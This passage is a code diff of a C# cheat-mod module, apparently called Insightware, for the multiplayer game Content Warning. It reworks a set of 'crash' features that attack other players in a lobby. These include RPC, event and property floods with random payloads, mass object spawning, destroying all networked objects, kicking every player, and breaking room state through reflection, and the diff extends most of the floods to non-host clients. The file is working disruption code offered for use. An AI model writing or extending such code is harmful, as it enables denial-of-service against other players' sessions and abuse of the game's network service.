@@ -1,10 +1,13 @@
 ﻿using ContentWarning;
+using ExitGames.Client.Photon;
 using Photon.Pun;
+using Photon.Realtime;
+using Steamworks;
 using System;
+using System.Collections;
 using System.Collections.Generic;
 using System.Linq;
 using System.Reflection;
-using System.Threading;
 using UnityEngine;
 using Hashtable = ExitGames.Client.Photon.Hashtable;
 
@@ -14,375 +17,367 @@ namespace Insightware
     {
         private static MainController mainController;
         private static bool initialized = false;
+        private static LobbyController _instance;
+
+        public static bool IsCrashing { get; private set; }
 
         public static void Initialize(MainController controller)
         {
             mainController = controller;
             initialized = true;
+
+            if (_instance == null)
+            {
+                var go = new GameObject("LobbyControllerRunner");
+                UnityEngine.Object.DontDestroyOnLoad(go);
+                _instance = go.AddComponent<LobbyController>();
+            }
+
             MainController.logger.LogInfo("🎮 LobbyController инициализирован");
         }
 
-        // ==================== CRASH МЕТОДЫ ====================
+        private static LobbyController GetRunner()
+        {
+            if (_instance == null) Initialize(mainController);
+            return _instance;
+        }
 
-        /// <summary>
-        /// Флудит RPC вызовами для перегрузки сети
-        /// </summary>
+        private static bool IsMaster => PhotonNetwork.IsMasterClient;
+
+        // ============================================================
+        //  ПРОВЕРКА: мы всё ещё в игре?
+        // ============================================================
+        private static bool IsStillInGame()
+        {
+            if (!PhotonNetwork.InRoom) return false;
+            var state = PhotonNetwork.NetworkClientState;
+            if (state == ClientState.Disconnected) return false;
+            if (state == ClientState.Disconnecting) return false;
+            if (state == ClientState.PeerCreated) return false;
+            return true;
+        }
+
+        // ============================================================
+        //  ОСТАНОВКА ВСЕХ КРАШ-КОРУТИН
+        // ============================================================
+        public static void StopAllCrashes()
+        {
+            IsCrashing = false;
+            if (_instance != null)
+            {
+                _instance.StopAllCoroutines();
+                MainController.logger.LogInfo("🛑 Все crash-корутины остановлены");
+            }
+        }
+
+        private static void StartCrash(IEnumerator coroutine, string logName)
+        {
+            if (IsCrashing)
+            {
+                MainController.logger.LogInfo($"[Crash] {logName} пропущен — уже идёт краш");
+                return;
+            }
+
+            IsCrashing = true;
+            MainController.logger.LogInfo($"[Crash] Запуск: {logName}");
+            GetRunner().StartCoroutine(coroutine);
+        }
+
+        private void Update()
+        {
+            if (IsCrashing && !IsStillInGame())
+            {
+                StopAllCrashes();
+            }
+        }
+
+        // ============================================================
+        //  RPC FLOOD
+        // ============================================================
         public static void CrashLobbyRPCFlood()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                Notification.Info("Crash", "Starting RPC flood...", NotificationDuration.med);
-                MainController.logger.LogInfo("💥 Starting RPC flood attack...");
-
-                PhotonView[] views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
-                if (views.Length == 0)
-                {
-                    MainController.logger.LogError("No PhotonViews found!");
-                    return;
-                }
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        for (int i = 0; i < 10000; i++)
-                        {
-                            foreach (PhotonView view in views)
-                            {
-                                if (view != null)
-                                {
-                                    try
-                                    {
-                                        view.RPC("RPCA_SlowFor", RpcTarget.All, new object[] { 0.001f, 999f });
-                                        view.RPC("RPCA_PlayerDie", RpcTarget.All, new object[0]);
-                                        view.RPC("RPCA_OpenDoor", RpcTarget.All, new object[0]);
-                                        view.RPC("RPCA_CloseDoor", RpcTarget.All, new object[0]);
-                                        view.RPC("RPCA_SyncTransform", RpcTarget.All, new object[] {
-                                            Vector3.zero,
-                                            Quaternion.identity
-                                        });
-
-                                        byte[] largeData = new byte[60000];
-                                        new System.Random().NextBytes(largeData);
-                                        view.RPC("RPCA_SyncData", RpcTarget.All, new object[] { largeData });
-                                    }
-                                    catch { }
-                                }
-                            }
-
-                            if (i % 500 == 0)
-                            {
-                                System.GC.Collect();
-                            }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"RPC flood thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 RPC flood started!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
-            {
-                MainController.logger.LogError($"RPC flood error: {ex.Message}");
-            }
+
+            if (IsMaster)
+                StartCrash(RpcFloodHost(), "RPC Flood (HOST)");
+            else
+                StartCrash(RpcFloodClient(), "RPC Flood (CLIENT)");
         }
 
-        /// <summary>
-        /// Спавнит тысячи объектов для перегрузки
-        /// </summary>
+        private static IEnumerator RpcFloodHost()
+        {
+            var views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
+            if (views.Length == 0)
+            {
+                MainController.logger.LogError("No PhotonViews found!");
+                StopAllCrashes();
+                yield break;
+            }
+
+            var bigPayload = new byte[2048];
+            new System.Random().NextBytes(bigPayload);
+
+            for (int i = 0; i < 20000; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                foreach (var view in views)
+                {
+                    if (view == null) continue;
+                    try
+                    {
+                        view.RPC("RPC_DoesNotExist_Flood", RpcTarget.Others, bigPayload);
+                        view.RPC("RPCA_SyncTransform", RpcTarget.Others,
+                            new object[] { Vector3.zero, Quaternion.identity });
+                        view.RPC("RPCA_SlowFor", RpcTarget.Others, new object[] { 0.001f, 999f });
+                    }
+                    catch { }
+                }
+
+                if (i % 50 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 RPC flood HOST done");
+            StopAllCrashes();
+        }
+
+        private static IEnumerator RpcFloodClient()
+        {
+            if (Player.localPlayer == null || Player.localPlayer.refs == null
+                || Player.localPlayer.refs.view == null)
+            {
+                MainController.logger.LogError("No local PhotonView!");
+                StopAllCrashes();
+                yield break;
+            }
+
+            var myView = Player.localPlayer.refs.view;
+            var bigPayload = new byte[2048];
+            new System.Random().NextBytes(bigPayload);
+
+            for (int i = 0; i < 20000; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    myView.RPC("RPC_DoesNotExist_Flood", RpcTarget.Others, bigPayload);
+                    myView.RPC("RPCA_SyncTransform", RpcTarget.Others,
+                        new object[] { Vector3.one * 99999f, Quaternion.identity });
+                }
+                catch { }
+
+                if (i % 50 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 RPC flood CLIENT done");
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  INSTANTIATE FLOOD
+        // ============================================================
         public static void CrashLobbyInstantiateFlood()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                Notification.Info("Crash", "Spawning thousands of objects...", NotificationDuration.med);
-                MainController.logger.LogInfo("💥 Starting instantiate flood...");
-
-                ItemInstance[] items = UnityEngine.Object.FindObjectsOfType<ItemInstance>();
-                if (items.Length == 0)
-                {
-                    MainController.logger.LogError("No items found to duplicate!");
-                    return;
-                }
-
-                Item randomItem = items[UnityEngine.Random.Range(0, items.Length)].item;
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        for (int i = 0; i < 5000; i++)
-                        {
-                            try
-                            {
-                                Vector3 spawnPos = new Vector3(
-                                    UnityEngine.Random.Range(-100f, 100f),
-                                    UnityEngine.Random.Range(-20f, 20f),
-                                    UnityEngine.Random.Range(-100f, 100f)
-                                );
-
-                                if (Player.localPlayer != null)
-                                {
-                                    Player.localPlayer.RequestCreatePickup(
-                                        randomItem,
-                                        new ItemInstanceData(Guid.NewGuid()),
-                                        spawnPos,
-                                        Quaternion.identity
-                                    );
-                                }
-                            }
-                            catch { }
-
-                            if (i % 100 == 0)
-                            {
-                                System.GC.Collect();
-                            }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Instantiate flood thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Instantiate flood started!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
+
+            if (!IsMaster)
             {
-                MainController.logger.LogError($"Instantiate flood error: {ex.Message}");
+                Notification.Error("Crash", "Only HOST can instantiate!", NotificationDuration.med);
+                return;
             }
+
+            var items = UnityEngine.Object.FindObjectsOfType<ItemInstance>();
+            if (items.Length == 0)
+            {
+                MainController.logger.LogError("No items found to duplicate!");
+                return;
+            }
+
+            Item randomItem = items[UnityEngine.Random.Range(0, items.Length)].item;
+            StartCrash(InstantiateFloodCoroutine(randomItem), "Instantiate Flood");
         }
 
-        /// <summary>
-        /// Создает утечку памяти
-        /// </summary>
+        private static IEnumerator InstantiateFloodCoroutine(Item randomItem)
+        {
+            for (int i = 0; i < 5000; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    Vector3 spawnPos = new Vector3(
+                        UnityEngine.Random.Range(-100f, 100f),
+                        UnityEngine.Random.Range(-20f, 20f),
+                        UnityEngine.Random.Range(-100f, 100f));
+
+                    if (Player.localPlayer != null)
+                    {
+                        Player.localPlayer.RequestCreatePickup(
+                            randomItem,
+                            new ItemInstanceData(Guid.NewGuid()),
+                            spawnPos,
+                            Quaternion.identity);
+                    }
+                }
+                catch { }
+
+                if (i % 20 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 Instantiate flood done");
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  MEMORY / BIG PAYLOAD
+        // ============================================================
         public static void CrashLobbyMemoryLeak()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                MainController.logger.LogInfo("💥 Starting memory leak attack...");
-                Notification.Info("Crash", "Memory leak attack started!", NotificationDuration.med);
-
-                List<byte[]> memoryLeak = new List<byte[]>();
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        while (true)
-                        {
-                            try
-                            {
-                                byte[] data = new byte[10000000];
-                                memoryLeak.Add(data);
-                                new System.Random().NextBytes(data);
-                                System.GC.Collect();
-                                string hugeString = new string('X', 100000);
-                                Thread.Sleep(1);
-                            }
-                            catch (OutOfMemoryException)
-                            {
-                                MainController.logger.LogError("Memory leak attack: OUT OF MEMORY!");
-                                break;
-                            }
-                            catch { }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Memory leak thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Memory leak attack started!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
-            {
-                MainController.logger.LogError($"Memory leak error: {ex.Message}");
-            }
+
+            StartCrash(BigPayloadFlood(), "Big Payload Flood");
         }
 
-        /// <summary>
-        /// Уничтожает все объекты в сцене
-        /// </summary>
+        private static IEnumerator BigPayloadFlood()
+        {
+            var opts = new RaiseEventOptions { Receivers = ReceiverGroup.Others };
+            var send = SendOptions.SendReliable;
+
+            for (int i = 0; i < 500; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    var payload = new object[] { new byte[100_000] };
+                    new System.Random().NextBytes((byte[])payload[0]);
+                    PhotonNetwork.RaiseEvent(210, payload, opts, send);
+                }
+                catch { }
+
+                yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 Big payload flood done");
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  DESTROY EVERYTHING
+        // ============================================================
         public static void DestroyEverything()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                Notification.Info("Crash", "Destroying all objects...", NotificationDuration.med);
-                MainController.logger.LogInfo("💥 Destroying everything...");
-
-                int destroyedCount = 0;
-
-                PhotonView[] views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
-                foreach (PhotonView view in views)
-                {
-                    if (view != null && view.IsMine)
-                    {
-                        try
-                        {
-                            PhotonNetwork.Destroy(view.gameObject);
-                            destroyedCount++;
-                        }
-                        catch { }
-                    }
-                }
-
-                ItemInstance[] items = UnityEngine.Object.FindObjectsOfType<ItemInstance>();
-                foreach (ItemInstance item in items)
-                {
-                    if (item != null)
-                    {
-                        try
-                        {
-                            UnityEngine.Object.Destroy(item.gameObject);
-                            destroyedCount++;
-                        }
-                        catch { }
-                    }
-                }
-
-                Pickup[] pickups = UnityEngine.Object.FindObjectsOfType<Pickup>();
-                foreach (Pickup pickup in pickups)
-                {
-                    if (pickup != null)
-                    {
-                        try
-                        {
-                            UnityEngine.Object.Destroy(pickup.gameObject);
-                            destroyedCount++;
-                        }
-                        catch { }
-                    }
-                }
-
-                Player[] monsters = UnityEngine.Object.FindObjectsOfType<Player>()
-                    .Where(p => p != null && p.ai)
-                    .ToArray();
-
-                foreach (Player monster in monsters)
-                {
-                    if (monster != null && monster.refs != null && monster.refs.view != null)
-                    {
-                        try
-                        {
-                            PhotonNetwork.Destroy(monster.refs.view.gameObject);
-                            destroyedCount++;
-                        }
-                        catch { }
-                    }
-                }
-
-                GameObject[] taggedItems = GameObject.FindGameObjectsWithTag("Item");
-                foreach (GameObject obj in taggedItems)
-                {
-                    if (obj != null)
-                    {
-                        try
-                        {
-                            UnityEngine.Object.Destroy(obj);
-                            destroyedCount++;
-                        }
-                        catch { }
-                    }
-                }
-
-                MainController.logger.LogInfo($"💥 Destroyed {destroyedCount} objects!");
-                Notification.Info("Crash", $"Destroyed {destroyedCount} objects!", NotificationDuration.med);
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
+
+            if (!IsMaster)
             {
-                MainController.logger.LogError($"Destroy everything error: {ex.Message}");
+                Notification.Error("Crash", "Only HOST can destroy!", NotificationDuration.med);
+                return;
             }
+
+            StartCrash(DestroyEverythingCoroutine(), "Destroy Everything");
         }
 
-        /// <summary>
-        /// Кикает всех игроков из комнаты
-        /// </summary>
+        private static IEnumerator DestroyEverythingCoroutine()
+        {
+            int destroyedCount = 0;
+
+            var views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
+            foreach (var view in views)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+                if (view == null || !view.IsMine) continue;
+                try { PhotonNetwork.Destroy(view.gameObject); destroyedCount++; }
+                catch { }
+                if (destroyedCount % 20 == 0) yield return null;
+            }
+
+            var items = UnityEngine.Object.FindObjectsOfType<ItemInstance>();
+            foreach (var item in items)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+                if (item == null) continue;
+                try { UnityEngine.Object.Destroy(item.gameObject); destroyedCount++; }
+                catch { }
+                if (destroyedCount % 20 == 0) yield return null;
+            }
+
+            var pickups = UnityEngine.Object.FindObjectsOfType<Pickup>();
+            foreach (var pickup in pickups)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+                if (pickup == null) continue;
+                try { UnityEngine.Object.Destroy(pickup.gameObject); destroyedCount++; }
+                catch { }
+                if (destroyedCount % 20 == 0) yield return null;
+            }
+
+            var monsters = UnityEngine.Object.FindObjectsOfType<Player>()
+                .Where(p => p != null && p.ai).ToArray();
+
+            foreach (var monster in monsters)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+                if (monster?.refs?.view == null) continue;
+                try { PhotonNetwork.Destroy(monster.refs.view.gameObject); destroyedCount++; }
+                catch { }
+                if (destroyedCount % 20 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo($"💥 Destroyed {destroyedCount} objects!");
+            Notification.Info("Crash", $"Destroyed {destroyedCount} objects!", NotificationDuration.med);
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  KICK ALL
+        // ============================================================
         public static void KickAllPlayers()
         {
+            if (!PhotonNetwork.InRoom)
+            {
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
+            }
+
+            if (!IsMaster)
+            {
+                Notification.Error("Crash", "Only HOST can kick!", NotificationDuration.med);
+                return;
+            }
+
             try
             {
-                if (!PhotonNetwork.IsMasterClient)
+                var players = PhotonNetwork.CurrentRoom?.Players?.Values?.ToArray()
+                              ?? new Photon.Realtime.Player[0];
+                int kicked = 0;
+
+                foreach (var p in players)
                 {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
+                    if (p == null || p.IsMasterClient || p == PhotonNetwork.LocalPlayer) continue;
+                    try { PhotonNetwork.CloseConnection(p); kicked++; }
+                    catch { }
                 }
 
-                MainController.logger.LogInfo("👢 Kicking all players...");
-                Notification.Info("Crash", "Kicking all players...", NotificationDuration.med);
-
-                Photon.Realtime.Player[] players = PhotonNetwork.CurrentRoom?.Players?.Values?.ToArray() ?? new Photon.Realtime.Player[0];
-                int kickedCount = 0;
-
-                foreach (Photon.Realtime.Player player in players)
-                {
-                    if (player != null && !player.IsMasterClient && player != PhotonNetwork.LocalPlayer)
-                    {
-                        try
-                        {
-                            PhotonNetwork.CloseConnection(player);
-                            kickedCount++;
-                            MainController.logger.LogInfo($"Kicked: {player.NickName}");
-                        }
-                        catch (Exception ex)
-                        {
-                            MainController.logger.LogError($"Failed to kick {player.NickName}: {ex.Message}");
-                        }
-                    }
-                }
-
-                if (kickedCount == 0)
-                {
-                    if (PhotonNetwork.CurrentRoom != null)
-                    {
-                        PhotonNetwork.CurrentRoom.IsOpen = false;
-                        PhotonNetwork.CurrentRoom.IsVisible = false;
-                        MainController.logger.LogInfo("Room closed and hidden");
-                    }
-
-                    PhotonView[] views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
-                    foreach (PhotonView view in views)
-                    {
-                        if (view != null && view.IsMine)
-                        {
-                            try
-                            {
-                                view.RPC("RPCA_DisconnectPlayer", RpcTarget.All, new object[0]);
-                            }
-                            catch { }
-                        }
-                    }
-                }
-
-                MainController.logger.LogInfo($"👢 Kicked {kickedCount} players!");
-                Notification.Info("Crash", $"Kicked {kickedCount} players!", NotificationDuration.med);
+                MainController.logger.LogInfo($"👢 Kicked {kicked} players");
+                Notification.Info("Crash", $"Kicked {kicked} players!", NotificationDuration.med);
             }
             catch (Exception ex)
             {
@@ -390,334 +385,358 @@ namespace Insightware
             }
         }
 
-        /// <summary>
-        /// Вызывает краш через бесконечный цикл
-        /// </summary>
+        // ============================================================
+        //  LOCAL FREEZE
+        // ============================================================
         public static void CrashLobbyInfiniteLoop()
         {
-            try
+            StartCrash(LocalInfiniteLoop(), "Local Freeze");
+        }
+
+        private static IEnumerator LocalInfiniteLoop()
+        {
+            while (true)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
 
-                MainController.logger.LogInfo("💥 Starting infinite loop crash...");
-                Notification.Info("Crash", "Infinite loop started!", NotificationDuration.med);
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        while (true)
-                        {
-                            for (int i = 0; i < int.MaxValue; i++)
-                            {
-                                double result = Math.Sin(i) * Math.Cos(i) * Math.Tan(i);
-                                if (i % 1000000 == 0)
-                                {
-                                    byte[] data = new byte[1000000];
-                                    new System.Random().NextBytes(data);
-                                }
-                            }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Infinite loop thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Infinite loop crash started!");
-            }
-            catch (Exception ex)
-            {
-                MainController.logger.LogError($"Infinite loop error: {ex.Message}");
+                var junk = new byte[10_000_000];
+                new System.Random().NextBytes(junk);
+                yield return null;
             }
         }
 
-        /// <summary>
-        /// Перегружает сеть спамом через RPC
-        /// </summary>
+        // ============================================================
+        //  EVENT FLOOD
+        // ============================================================
         public static void CrashLobbyNetworkSpam()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                MainController.logger.LogInfo("💥 Starting network spam...");
-                Notification.Info("Crash", "Network spam started!", NotificationDuration.med);
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        PhotonView[] views = UnityEngine.Object.FindObjectsOfType<PhotonView>();
-
-                        while (true)
-                        {
-                            try
-                            {
-                                foreach (PhotonView view in views)
-                                {
-                                    if (view != null && view.IsMine)
-                                    {
-                                        try
-                                        {
-                                            byte[] largeData = new byte[50000];
-                                            new System.Random().NextBytes(largeData);
-
-                                            view.RPC("RPCA_SyncTransform", RpcTarget.All, new object[] {
-                                                UnityEngine.Random.insideUnitSphere * 1000,
-                                                UnityEngine.Random.rotation,
-                                                largeData
-                                            });
-
-                                            view.RPC("RPCA_SlowFor", RpcTarget.All, new object[] {
-                                                0.001f,
-                                                999f
-                                            });
-                                        }
-                                        catch { }
-                                    }
-                                }
-
-                                if (PhotonNetwork.CurrentRoom != null)
-                                {
-                                    Hashtable properties = new Hashtable();
-                                    properties["crash_" + UnityEngine.Random.Range(0, 99999)] = UnityEngine.Random.Range(0, 99999);
-                                    PhotonNetwork.CurrentRoom.SetCustomProperties(properties);
-                                }
-
-                                Thread.Sleep(5);
-                            }
-                            catch { }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Network spam thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Network spam started!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
-            {
-                MainController.logger.LogError($"Network spam error: {ex.Message}");
-            }
+
+            StartCrash(EventFlood(IsMaster), "Event Flood");
         }
 
-        /// <summary>
-        /// Крашит лобби через переполнение комнаты
-        /// </summary>
+        private static IEnumerator EventFlood(bool isHost)
+        {
+            var payload = new object[] { new byte[800] };
+            new System.Random().NextBytes((byte[])payload[0]);
+
+            var opts = new RaiseEventOptions { Receivers = ReceiverGroup.Others };
+            var sendFast = SendOptions.SendUnreliable;
+
+            int total = isHost ? 30000 : 50000;
+
+            for (int i = 0; i < total; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    PhotonNetwork.RaiseEvent(200, payload, opts, sendFast);
+                    PhotonNetwork.RaiseEvent(201, payload, opts, sendFast);
+                    PhotonNetwork.RaiseEvent(202, payload, opts, sendFast);
+                }
+                catch { }
+
+                if (i % 100 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 Event flood done");
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  PROPERTY FLOOD
+        // ============================================================
         public static void CrashLobbyOverflow()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                MainController.logger.LogInfo("💥 Starting lobby overflow...");
-                Notification.Info("Crash", "Lobby overflow started!", NotificationDuration.med);
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        for (int i = 0; i < 1000; i++)
-                        {
-                            try
-                            {
-                                Hashtable properties = new Hashtable();
-                                for (int j = 0; j < 100; j++)
-                                {
-                                    properties["player_" + i + "_" + j] = "fake_" + UnityEngine.Random.Range(0, 99999);
-                                }
-
-                                if (PhotonNetwork.CurrentRoom != null)
-                                {
-                                    PhotonNetwork.CurrentRoom.SetCustomProperties(properties);
-                                }
-                            }
-                            catch { }
-
-                            if (i % 10 == 0)
-                            {
-                                System.GC.Collect();
-                            }
-                        }
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Overflow thread error: {ex.Message}");
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Lobby overflow started!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
-            {
-                MainController.logger.LogError($"Overflow error: {ex.Message}");
-            }
+
+            StartCrash(PropertyFlood(), "Property Flood");
         }
 
-        /// <summary>
-        /// Вызывает Exception для краша
-        /// </summary>
+        private static IEnumerator PropertyFlood()
+        {
+            for (int i = 0; i < 5000; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    var props = new Hashtable();
+                    for (int j = 0; j < 30; j++)
+                    {
+                        props[$"flood_{i}_{j}"] = new string('X', 200);
+                    }
+
+                    PhotonNetwork.LocalPlayer.SetCustomProperties(props);
+
+                    if (IsMaster && PhotonNetwork.CurrentRoom != null)
+                    {
+                        PhotonNetwork.CurrentRoom.SetCustomProperties(props);
+                    }
+                }
+                catch { }
+
+                if (i % 20 == 0) yield return null;
+            }
+
+            MainController.logger.LogInfo("💥 Property flood done");
+            StopAllCrashes();
+        }
+
+        // ============================================================
+        //  EXCEPTION
+        // ============================================================
         public static void CrashLobbyException()
         {
             try
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                MainController.logger.LogInfo("💥 Throwing crash exception...");
-                Notification.Info("Crash", "Throwing exception!", NotificationDuration.med);
-
-                ThreadPool.QueueUserWorkItem((state) =>
-                {
-                    try
-                    {
-                        throw new Exception("Lobby crash initiated by Insightware!");
-                    }
-                    catch (Exception ex)
-                    {
-                        MainController.logger.LogError($"Crash exception: {ex.Message}");
-
-                        try
-                        {
-                            var method = typeof(Application).GetMethod("Quit",
-                                BindingFlags.Public | BindingFlags.Static,
-                                null, new Type[] { typeof(int) }, null);
-                            if (method != null)
-                            {
-                                method.Invoke(null, new object[] { 0 });
-                            }
-                        }
-                        catch { }
-                    }
-                });
-
-                MainController.logger.LogInfo("💥 Exception crash started!");
+                Notification.Info("Crash", "Throwing exception (local)", NotificationDuration.med);
+                throw new Exception("Lobby crash initiated by Insightware!");
             }
             catch (Exception ex)
             {
-                MainController.logger.LogError($"Exception crash error: {ex.Message}");
+                MainController.logger.LogError($"Crash exception: {ex.Message}");
             }
         }
 
-        /// <summary>
-        /// Меняет настройки комнаты для дестабилизации
-        /// </summary>
+        // ============================================================
+        //  DESTABILIZE
+        // ============================================================
         public static void DestabilizeRoom()
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
-
-                MainController.logger.LogInfo("💥 Destabilizing room...");
-                Notification.Info("Crash", "Destabilizing room!", NotificationDuration.med);
-
-                if (PhotonNetwork.CurrentRoom != null)
-                {
-                    PhotonNetwork.CurrentRoom.IsOpen = false;
-                    PhotonNetwork.CurrentRoom.IsVisible = false;
-                    PhotonNetwork.CurrentRoom.MaxPlayers = 0;
-
-                    Hashtable properties = new Hashtable();
-                    for (int i = 0; i < 100; i++)
-                    {
-                        properties["crash_prop_" + i] = new string('X', 10000);
-                    }
-                    PhotonNetwork.CurrentRoom.SetCustomProperties(properties);
-
-                    try
-                    {
-                        var roomField = typeof(PhotonNetwork).GetField("room",
-                            BindingFlags.NonPublic | BindingFlags.Static);
-                        if (roomField != null)
-                        {
-                            roomField.SetValue(null, null);
-                        }
-                    }
-                    catch { }
-                }
-
-                MainController.logger.LogInfo("💥 Room destabilized!");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
             }
-            catch (Exception ex)
+
+            if (!IsMaster)
             {
-                MainController.logger.LogError($"Destabilize room error: {ex.Message}");
+                Notification.Error("Crash", "Only HOST can destabilize!", NotificationDuration.med);
+                return;
             }
+
+            MainController.logger.LogInfo("💥 Destabilizing room...");
+            Notification.Info("Crash", "Destabilizing room!", NotificationDuration.med);
+
+            if (PhotonNetwork.CurrentRoom != null)
+            {
+                PhotonNetwork.CurrentRoom.IsOpen = false;
+                PhotonNetwork.CurrentRoom.IsVisible = false;
+                PhotonNetwork.CurrentRoom.MaxPlayers = 0;
+
+                Hashtable properties = new Hashtable();
+                for (int i = 0; i < 100; i++)
+                {
+                    properties["crash_prop_" + i] = new string('X', 10000);
+                }
+                PhotonNetwork.CurrentRoom.SetCustomProperties(properties);
+
+                try
+                {
+                    var roomField = typeof(PhotonNetwork).GetField("room",
+                        BindingFlags.NonPublic | BindingFlags.Static);
+                    roomField?.SetValue(null, null);
+                }
+                catch { }
+            }
+
+            MainController.logger.LogInfo("💥 Room destabilized!");
         }
 
-        /// <summary>
-        /// Пытается изменить имя комнаты через рефлексию
-        /// </summary>
+        // ============================================================
+        //  CHANGE ROOM NAME
+        // ============================================================
         public static void ChangeRoomName(string newName)
         {
-            try
+            if (!PhotonNetwork.InRoom)
             {
-                if (!PhotonNetwork.IsMasterClient)
-                {
-                    Notification.Error("Crash", "You must be the host!", NotificationDuration.med);
-                    return;
-                }
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
+            }
 
-                if (PhotonNetwork.CurrentRoom == null)
-                {
-                    MainController.logger.LogError("Room is null!");
-                    return;
-                }
+            if (!IsMaster)
+            {
+                Notification.Error("Crash", "Only HOST can change room name!", NotificationDuration.med);
+                return;
+            }
 
-                // Пытаемся изменить имя комнаты через рефлексию
-                var roomType = PhotonNetwork.CurrentRoom.GetType();
-                var nameField = roomType.GetField("name",
+            if (PhotonNetwork.CurrentRoom == null)
+            {
+                MainController.logger.LogError("Room is null!");
+                return;
+            }
+
+            var roomType = PhotonNetwork.CurrentRoom.GetType();
+            var nameField = roomType.GetField("name",
